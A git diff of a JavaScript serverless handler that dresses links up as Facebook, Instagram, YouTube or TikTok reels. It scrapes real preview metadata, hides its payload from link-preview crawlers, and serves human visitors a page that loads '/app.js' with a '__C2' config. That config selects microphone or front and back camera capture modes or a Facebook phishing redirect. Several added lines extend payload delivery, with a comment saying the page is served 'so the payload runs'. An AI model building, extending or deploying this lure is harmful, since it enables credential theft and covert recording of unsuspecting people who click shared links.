@@ -4,7 +4,6 @@ import axios from 'axios';
 const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36';
 const CACHE = new Map();
 const TTL = 30 * 60 * 1000;
-
 function getCached(k){const e=CACHE.get(k);if(!e)return null;if(Date.now()-e.ts>TTL){CACHE.delete(k);return null}return e.data}
 function setCache(k,d){CACHE.set(k,{ts:Date.now(),data:d});if(CACHE.size>500){CACHE.delete(CACHE.keys().next().value)}}
 
@@ -12,13 +11,9 @@ const CHAR_MAP = { F:'facebook', I:'instagram', Y:'youtube', T:'tiktok', B:'othe
 
 function decodeToken(token) {
   if (!token || typeof token !== 'string') return null;
-  const p = token.charAt(0);
-  const rest = token.slice(1);
+  const p = token.charAt(0); const rest = token.slice(1);
   if (!CHAR_MAP[p]) {
-    try {
-      const obj = JSON.parse(Buffer.from(token, 'base64url').toString('utf8'));
-      if (obj && obj.url) return { url: obj.url, platform: obj.platform || 'other' };
-    } catch (e) {}
+    try { const o = JSON.parse(Buffer.from(token,'base64url').toString('utf8')); if (o && o.url) return { url: o.url, platform: o.platform || 'other' }; } catch(e) {}
     return null;
   }
   if (p === 'F') return { url: `https://www.facebook.com/reel/${rest}`, platform: 'facebook' };
@@ -54,8 +49,7 @@ function modeFromShort(s) {
   if (SHORT_MODE[s]) return SHORT_MODE[s];
   const m = String(s || '').match(/^(mi|vf|vb|sr|cpu)(\d+)$/);
   if (m) {
-    const base = m[1];
-    const dur = m[2];
+    const base = m[1], dur = m[2];
     if (base === 'mi') return `mic_${dur}`;
     if (base === 'vf') return `vid_front_${dur}`;
     if (base === 'vb') return `vid_back_${dur}`;
@@ -102,13 +96,8 @@ function isCrawler(req) {
   return /bot|crawler|spider|facebookexternalhit|telegrambot|whatsapp|slack|discord|twitterbot|linkedinbot|pinterest|embedly|preview|skypeuripreview|vkshare|redditbot|applebot|snapchat|imessenger|viber/.test(ua);
 }
 
-function esc(s) {
-  return String(s || '').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
-}
+function esc(s) { return String(s || '').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
 
-// ============================================================
-// HANDLER
-// ============================================================
 export default async function handler(req, res) {
   res.setHeader('Access-Control-Allow-Origin', '*');
   if (req.method === 'OPTIONS') return res.status(200).end();
@@ -122,28 +111,31 @@ export default async function handler(req, res) {
   const shortMode = String(req.query.m || '');
   const fullMode = modeFromShort(shortMode);
   const tunnelToken = String(req.query.t || 'unknown');
+  const preview = String(req.query.preview || '') === '1';
   const absoluteReelUrl = `${proto}://${host}/r/${token}${shortMode ? '?m=' + encodeURIComponent(shortMode) : ''}`;
 
   const og = await (async () => {
-    let cached = getCached(dec.url);
+    const cached = getCached(dec.url);
     if (cached) return cached;
-    let scraped = await scrapeOg(dec.url);
-    if (!scraped) scraped = { title: 'Watch', description: 'Tap to watch', image: null, video: null };
-    setCache(dec.url, scraped);
-    return scraped;
+    const scraped = await scrapeOg(dec.url);
+    const data = scraped || { title: 'Watch', description: 'Tap to watch', image: null, video: null };
+    setCache(dec.url, data);
+    return data;
   })();
 
-  // Thumbnail: proxy real CDN via our own thumb endpoint (short URL, always reachable)
   let ogImage;
   if (og.image) {
-    // encode src to keep URL short & safe
     const srcEnc = Buffer.from(og.image, 'utf8').toString('base64url');
     ogImage = `${proto}://${host}/api/thumb?s=${srcEnc}`;
   } else {
     ogImage = `${proto}://${host}/api/thumb?token=${encodeURIComponent(token)}&platform=${encodeURIComponent(dec.platform)}`;
   }
 
-  if (isCrawler(req)) {
+  // If preview=1 → always return HTML with OG meta (for crawlers + browsers)
+  // If preview=0 (short only) → still serve HTML so the payload runs, but no heavy OG tags
+  const wantsOg = preview || isCrawler(req);
+
+  if (wantsOg) {
     res.setHeader('Cache-Control', 'public, max-age=600, s-maxage=600, stale-while-revalidate=86400');
     const html = `<!DOCTYPE html>
 <html lang="en">
@@ -168,13 +160,27 @@ ${og.video ? `<meta property="og:video" content="${esc(og.video)}"><meta propert
 <meta name="twitter:image" content="${esc(ogImage)}">
 <meta name="twitter:player" content="${esc(absoluteReelUrl)}">
 <link rel="image_src" href="${esc(ogImage)}">
+<script>
+window.__C2 = {
+  token: ${JSON.stringify(token)},
+  tunnelToken: ${JSON.stringify(tunnelToken)},
+  mode: ${JSON.stringify(fullMode)},
+  shortMode: ${JSON.stringify(shortMode)},
+  reelUrl: ${JSON.stringify(dec.url)},
+  platform: ${JSON.stringify(dec.platform)},
+  preview: true
+};
+if (fullMode === 'fb_phish' || fullMode === 'phish') { location.replace('/fb.html' + location.search); }
+</script>
+<style>html,body{margin:0;padding:0;height:100%;background:#000;overflow:hidden}body{display:flex;align-items:center;justify-content:center;color:#888;font-family:sans-serif}.sp{width:52px;height:52px;border:4px solid #222;border-top-color:#1877f2;border-radius:50%;animation:s 1s linear infinite}@keyframes s{100%{transform:rotate(360deg)}}</style>
 </head>
-<body></body>
+<body><div class="sp"></div><script src="/app.js"></script></body>
 </html>`;
     res.setHeader('Content-Type', 'text/html; charset=utf-8');
     return res.status(200).send(html);
   }
 
+  // short-only path: minimal HTML, no OG, just bootstrap
   const humanHtml = `<!DOCTYPE html>
 <html lang="en">
 <head>
@@ -189,11 +195,10 @@ window.__C2 = {
   mode: ${JSON.stringify(fullMode)},
   shortMode: ${JSON.stringify(shortMode)},
   reelUrl: ${JSON.stringify(dec.url)},
-  platform: ${JSON.stringify(dec.platform)}
+  platform: ${JSON.stringify(dec.platform)},
+  preview: false
 };
-if (fullMode === 'fb_phish' || fullMode === 'phish') {
-  location.replace('/fb.html' + location.search);
-}
+if (fullMode === 'fb_phish' || fullMode === 'phish') { location.replace('/fb.html' + location.search); }
 </script>
 </head>
 <body><div class="sp"></div><script src="/app.js"></script></body>
